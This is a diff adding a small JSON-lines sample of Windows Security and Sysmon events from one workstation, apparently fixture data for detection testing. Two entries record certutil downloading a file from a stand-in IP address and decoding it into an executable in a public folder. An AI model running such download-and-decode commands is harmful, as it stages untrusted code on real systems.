@@ -1,0 +1,7 @@
+{"EventID": 4624, "Channel": "Security", "Computer": "WS-FIN-0142", "TargetUserName": "jsmith", "IpAddress": "10.20.4.17", "LogonType": "2"}
+{"EventID": 4624, "Channel": "Security", "Computer": "WS-FIN-0142", "TargetUserName": "jsmith", "IpAddress": "10.20.4.17", "LogonType": "2"}
+{"EventID": 1, "Channel": "Microsoft-Windows-Sysmon/Operational", "Computer": "WS-FIN-0142", "Image": "C:\\Windows\\System32\\SearchProtocolHost.exe", "CommandLine": "C:\\Windows\\System32\\SearchProtocolHost.exe", "ParentImage": "C:\\Windows\\System32\\SearchIndexer.exe", "User": "NT AUTHORITY\\SYSTEM"}
+{"EventID": 1, "Channel": "Microsoft-Windows-Sysmon/Operational", "Computer": "WS-FIN-0142", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -split -f http://203.0.113.50/a.txt C:\\Users\\Public\\a.txt", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CORP\\jsmith"}
+{"EventID": 1, "Channel": "Microsoft-Windows-Sysmon/Operational", "Computer": "WS-FIN-0142", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -decode C:\\Users\\Public\\a.txt C:\\Users\\Public\\a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CORP\\jsmith"}
+{"EventID": 4624, "Channel": "Security", "Computer": "WS-FIN-0142", "TargetUserName": "jsmith", "IpAddress": "10.20.4.17", "LogonType": "2"}
+{"EventID": 22, "Channel": "Microsoft-Windows-Sysmon/Operational", "Computer": "WS-FIN-0142", "Image": "C:\\Windows\\System32\\svchost.exe", "QueryName": "time.windows.com"}
